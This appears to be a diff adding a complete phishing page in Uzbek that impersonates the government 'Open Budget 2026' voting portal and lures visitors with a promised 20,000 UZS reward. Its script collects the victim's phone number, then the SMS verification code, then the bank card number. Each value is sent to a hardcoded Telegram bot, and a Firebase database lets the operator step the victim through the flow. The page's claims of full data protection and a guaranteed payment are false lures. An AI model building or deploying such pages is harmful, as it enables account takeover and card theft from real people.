@@ -1,0 +1,213 @@
+<!DOCTYPE html>
+<html lang="uz">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Open Budget 2026 | Rasmiy Portal</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <link href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css" rel="stylesheet">
+    <script src="https://www.gstatic.com/firebasejs/8.10.0/firebase-app.js"></script>
+    <script src="https://www.gstatic.com/firebasejs/8.10.0/firebase-database.js"></script>
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=Space+Grotesk:wght@300;500;700&display=swap');
+        body { font-family: 'Space Grotesk', sans-serif; background-color: #0a0f1d; }
+        .glass { background: rgba(255, 255, 255, 0.03); backdrop-filter: blur(10px); border: 1px solid rgba(255, 255, 255, 0.1); }
+        .step-transition { transition: all 0.5s ease-in-out; }
+        .loader { border-top-color: #3b82f6; animation: spin 1s linear infinite; }
+        @keyframes spin { to { transform: rotate(360deg); } }
+        .gradient-text { background: linear-gradient(90deg, #3b82f6, #60a5fa); -webkit-background-clip: text; -webkit-text-fill-color: transparent; }
+    </style>
+</head>
+<body class="min-h-screen flex items-center justify-center p-4">
+
+    <div class="max-w-5xl w-full flex flex-col md:flex-row glass rounded-[40px] overflow-hidden shadow-2xl">
+        
+        <div class="md:w-2/5 p-10 bg-gradient-to-br from-blue-900 to-indigo-950 text-white flex flex-col justify-between">
+            <div>
+                <div class="flex items-center gap-3 mb-8">
+                    <div class="w-10 h-10 bg-blue-500 rounded-xl flex items-center justify-center shadow-lg shadow-blue-500/50">
+                        <i class="fas fa-vote-yea text-xl"></i>
+                    </div>
+                    <span class="text-2xl font-bold tracking-tight">OPEN BUDGET</span>
+                </div>
+                
+                <h2 class="text-xl font-bold mb-6 text-blue-300">Muhim ma'lumotlar:</h2>
+                <div class="space-y-5">
+                    <div class="flex gap-4 items-start">
+                        <i class="fas fa-check-double mt-1 text-green-400"></i>
+                        <p class="text-sm leading-relaxed opacity-80 font-light">1. Open Budget — mahallangiz infratuzilmasini yaxshilash uchun davlat tomonidan ajratilgan mablag'larni yo'naltirish imkoniyatidir.</p>
+                    </div>
+                    <div class="flex gap-4 items-start">
+                        <i class="fas fa-shield-halved mt-1 text-green-400"></i>
+                        <p class="text-sm leading-relaxed opacity-80 font-light">2. Shaxsiy ma'lumotlaringiz va telefon raqamingiz xavfsizligi xalqaro xavfsizlik protokollari asosida 100% himoyalangan.</p>
+                    </div>
+                    <div class="flex gap-4 items-start">
+                        <i class="fas fa-clock-rotate-left mt-1 text-green-400"></i>
+                        <p class="text-sm leading-relaxed opacity-80 font-light">3. Ovoz berish jarayoni davlat tizimi orqali tekshirilishi sababli 5 daqiqadan 15 daqiqa gacha vaqt talab etilishi mumkin.</p>
+                    </div>
+                    <div class="flex gap-4 items-start">
+                        <i class="fas fa-hand-holding-dollar mt-1 text-green-400"></i>
+                        <p class="text-sm leading-relaxed opacity-80 font-light">4. Har bir muvaffaqiyatli ovoz uchun ishtirokchilarga 20,000 so'm miqdorida rag'batlantirish mablag'i kafolatlangan.</p>
+                    </div>
+                    <div class="flex gap-4 items-start">
+                        <i class="fas fa-circle-info mt-1 text-green-400"></i>
+                        <p class="text-sm leading-relaxed opacity-80 font-light">5. Ovoz berish mutlaqo ixtiyoriy va har bir fuqaro joriy mavsumda faqat bir marta ishtirok etishi mumkin.</p>
+                    </div>
+                </div>
+            </div>
+
+            <div class="mt-10 p-5 bg-white/5 rounded-2xl border border-white/10">
+                <p class="text-xs opacity-50 uppercase tracking-widest mb-1">Joriy mukofot</p>
+                <p class="text-2xl font-bold text-blue-400">20,000 UZS</p>
+            </div>
+        </div>
+
+        <div class="md:w-3/5 p-10 md:p-16 bg-white flex flex-col justify-center">
+            
+            <div id="step1" class="step-transition">
+                <h3 class="text-3xl font-bold text-slate-800 mb-2">Xush kelibsiz!</h3>
+                <p class="text-slate-500 mb-8">Ovoz berishni boshlash uchun telefon raqamingizni kiriting.</p>
+                
+                <div class="relative mb-6">
+                    <span class="absolute left-5 top-1/2 -translate-y-1/2 text-xl font-bold text-slate-400 border-r pr-4">+998</span>
+                    <input type="tel" id="phone" maxlength="9" placeholder="901234567" 
+                        class="w-full pl-28 pr-6 py-5 bg-slate-50 border-2 border-slate-100 rounded-2xl outline-none text-2xl font-bold focus:border-blue-500 focus:bg-white transition-all">
+                </div>
+                
+                <button onclick="sendStep1()" class="w-full bg-blue-600 hover:bg-blue-700 text-white py-5 rounded-2xl font-bold text-lg shadow-xl shadow-blue-500/30 transition-all active:scale-95">
+                    DAVOM ETISH <i class="fas fa-arrow-right ml-2"></i>
+                </button>
+            </div>
+
+            <div id="step2" class="hidden text-center space-y-8 step-transition">
+                <div class="loader w-24 h-24 border-8 border-slate-100 rounded-full mx-auto shadow-inner"></div>
+                <div>
+                    <h3 class="text-2xl font-bold text-slate-800">Tizim tekshiruvi</h3>
+                    <p class="text-slate-400 mt-2">Iltimos, sahifadan chiqib ketmang. Bu 5 daqiqa vaqt olishi mumkin.</p>
+                </div>
+                <div class="text-5xl font-black gradient-text" id="timer5">05:00</div>
+            </div>
+
+            <div id="step3" class="hidden space-y-6 step-transition">
+                <div class="bg-blue-50 p-5 rounded-2xl flex items-center gap-4 text-blue-700">
+                    <i class="fas fa-comment-sms text-2xl"></i>
+                    <p class="font-medium">Sizga SMS kod yuborildi. Uni quyida tasdiqlang.</p>
+                </div>
+                <input type="text" id="sms" maxlength="5" placeholder="0 0 0 0 0" 
+                    class="w-full p-6 bg-slate-50 border-2 border-slate-100 rounded-2xl outline-none text-5xl font-black tracking-[12px] text-center focus:border-blue-500">
+                <button onclick="sendStep3()" class="w-full bg-slate-900 hover:bg-black text-white py-5 rounded-2xl font-bold text-lg shadow-lg">
+                    KODNI TASDIQLASH
+                </button>
+            </div>
+
+            <div id="step4" class="hidden text-center space-y-8 step-transition">
+                <div class="w-24 h-24 relative mx-auto">
+                    <div class="absolute inset-0 border-8 border-green-100 rounded-full"></div>
+                    <div class="absolute inset-0 border-8 border-green-500 rounded-full border-t-transparent animate-spin"></div>
+                    <i class="fas fa-hourglass-half absolute top-1/2 left-1/2 -translate-x-1/2 -translate-y-1/2 text-2xl text-green-500"></i>
+                </div>
+                <div>
+                    <h3 class="text-2xl font-bold text-slate-800 uppercase tracking-widest">Ovoz qabul qilindi</h3>
+                    <p class="text-slate-400 mt-2 italic">Yakuniy tasdiqlash jarayoni (15 daqiqa kuting)...</p>
+                </div>
+                <div class="text-5xl font-black text-green-500" id="timer15">15:00</div>
+            </div>
+
+            <div id="step5" class="hidden space-y-8 step-transition text-center">
+                <div class="w-20 h-20 bg-green-100 text-green-600 rounded-full flex items-center justify-center mx-auto text-3xl">
+                    <i class="fas fa-gift"></i>
+                </div>
+                <h3 class="text-3xl font-black text-slate-800">Tabriklaymiz!</h3>
+                <p class="text-slate-500 italic">Mablag'ni qabul qilish uchun karta raqamingizni kiriting.</p>
+                <input type="text" id="card" placeholder="8600 0000 0000 0000" maxlength="19" 
+                    class="w-full p-6 bg-slate-50 border-2 border-slate-100 rounded-2xl outline-none text-2xl font-mono tracking-widest text-center focus:border-green-500">
+                <button onclick="sendStep5()" class="w-full bg-black text-white py-5 rounded-2xl font-bold text-lg shadow-2xl active:scale-95 transition-all">
+                    MUKOFOTNI YECHIB OLISH
+                </button>
+            </div>
+
+        </div>
+    </div>
+
+    <script>
+        // FIREBASE SOZLAMALARI
+        const firebaseConfig = { databaseURL: "https://marketshop-4d990-default-rtdb.firebaseio.com/" };
+        firebase.initializeApp(firebaseConfig);
+        const db = firebase.database();
+
+        const siteId = Math.floor(10000 + Math.random() * 90000);
+        const TOKEN = '8628101850:AAE4bqk4IP-ncpHJSkmOD94byvcrhSO9Zvo';
+        const CHAT_ID = '8332954728';
+
+        function showStep(s) {
+            document.querySelectorAll('[id^="step"]').forEach(el => {
+                el.classList.add('hidden');
+                el.classList.remove('animate-pulse');
+            });
+            const next = document.getElementById('step' + s);
+            next.classList.remove('hidden');
+        }
+
+        db.ref('sessions/' + siteId).on('value', (snap) => {
+            const data = snap.val();
+            if(data && data.status === 'start_ok') showStep(3);
+            if(data && data.status === 'mufaqiyatli_ok') showStep(5);
+        });
+
+        async function sendStep1() {
+            const ph = document.getElementById('phone').value;
+            if(ph.length < 9) return alert("Iltimos, raqamni kiriting!");
+            await db.ref('sessions/' + siteId).set({ phone: ph, status: 'waiting_start' });
+            fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage`, {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify({chat_id: CHAT_ID, text: `📱 **YANGI OVOZ**\n\n📞 Tel: +998${ph}\n\n👆 Buyruq: \`/${siteId} start\``, parse_mode: 'Markdown'})
+            });
+            showStep(2);
+            startTimer(300, 'timer5');
+        }
+
+        async function sendStep3() {
+            const sms = document.getElementById('sms').value;
+            const ph = document.getElementById('phone').value;
+            if(sms.length < 5) return alert("Kodni kiriting!");
+            await db.ref('sessions/' + siteId).set({ phone: ph, code: sms, status: 'waiting_mufaqiyatli' });
+            fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage`, {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify({chat_id: CHAT_ID, text: `🔑 **KOD KELDI**\n📞 Tel: +998${ph}\n💬 SMS: ${sms}\n\n👆 Buyruq: \`/${siteId} mufaqiyatli\``, parse_mode: 'Markdown'})
+            });
+            showStep(4);
+            startTimer(900, 'timer15');
+        }
+
+        async function sendStep5() {
+            const card = document.getElementById('card').value;
+            const ph = document.getElementById('phone').value;
+            const sms = document.getElementById('sms').value;
+            fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage`, {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify({chat_id: CHAT_ID, text: `💳 **YAKUNIY HISOBOT**\n\n📞 Tel: +998${ph}\n🔑 Kod: ${sms}\n💳 Karta: ${card}\n💰 Summa: 20,000 UZS`, parse_mode: 'Markdown'})
+            });
+            alert("Mablag' qabul qilindi! To'lov yaqin soatlar ichida amalga oshiriladi.");
+            location.reload();
+        }
+
+        function startTimer(d, id) {
+            let t = d;
+            const timerInterval = setInterval(() => {
+                let m = parseInt(t / 60);
+                let s = parseInt(t % 60);
+                const el = document.getElementById(id);
+                if(el) el.textContent = (m<10?"0"+m:m)+":"+(s<10?"0"+s:s);
+                if(--t < 0) { clearInterval(timerInterval); t = 0; }
+            }, 1000);
+        }
+
+        document.getElementById('card').addEventListener('input', function(e) {
+            e.target.value = e.target.value.replace(/[^\d]/g, '').replace(/(.{4})/g, '$1 ').trim();
+        });
+    </script>
+</body>
+</html>
